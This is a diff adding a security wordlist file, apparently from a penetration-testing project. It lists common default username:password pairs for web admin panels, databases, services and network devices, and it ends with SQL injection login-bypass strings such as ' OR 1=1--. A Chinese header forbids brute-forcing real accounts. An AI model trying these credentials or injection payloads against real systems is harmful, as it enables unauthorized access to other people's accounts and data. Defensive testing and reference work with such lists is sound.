@@ -1,0 +1,80 @@
+# ============================================================
+# ⚠️ 禁止用于对真实账号爆破
+# 用途：知识参考 / 公开文档佐证 / 字典构造基础
+# 按 Des-src-master CLAUDE.md 红线 11：禁止对真实账号试默认密码
+#   - 仅当厂商文档明文写"初始密码 admin/123456"时可作为事实引用
+#   - 禁止：固定密码爆破用户 / 固定用户爆破密码 / 对真实账号试字典
+# ============================================================
+# Default Credentials & Universal Passwords
+# Web Admin Panels
+admin:admin
+admin:123456
+admin:admin123
+admin:password
+admin:admin888
+admin:888888
+admin:12345678
+admin:123456789
+admin:passwd
+admin:1234
+root:root
+root:toor
+root:password
+root:123456
+root:admin
+test:test
+test:123456
+guest:guest
+user:user
+user:123456
+system:manager
+system:system
+sa:sa
+sa:password
+administrator:administrator
+Administrator:Admin123
+
+# Database
+root:root
+root:password
+root:toor
+root:mysql
+root:passwd
+SA:password
+sa:123456
+postgres:postgres
+postgres:password
+mongodb:mongodb
+oracle:oracle
+scott:tiger
+
+# Services
+tomcat:tomcat
+jenkins:jenkins
+admin:tomcat
+manager:manager
+weblogic:weblogic
+weblogic:welcome1
+wordpress:wordpress
+drupal:drupal
+joomla:joomla
+phpmyadmin:phpmyadmin
+
+# Network Devices
+cisco:cisco
+admin:cisco
+admin:admin
+admin:1234
+admin:password
+root:admin123
+
+# Universal SQL injection passwords
+admin'--
+admin' OR 1=1--
+admin' OR '1'='1
+admin'#
+admin'/*
+' OR 1=1--
+' OR '1'='1
+') OR ('1'='1
+' OR 1=1#
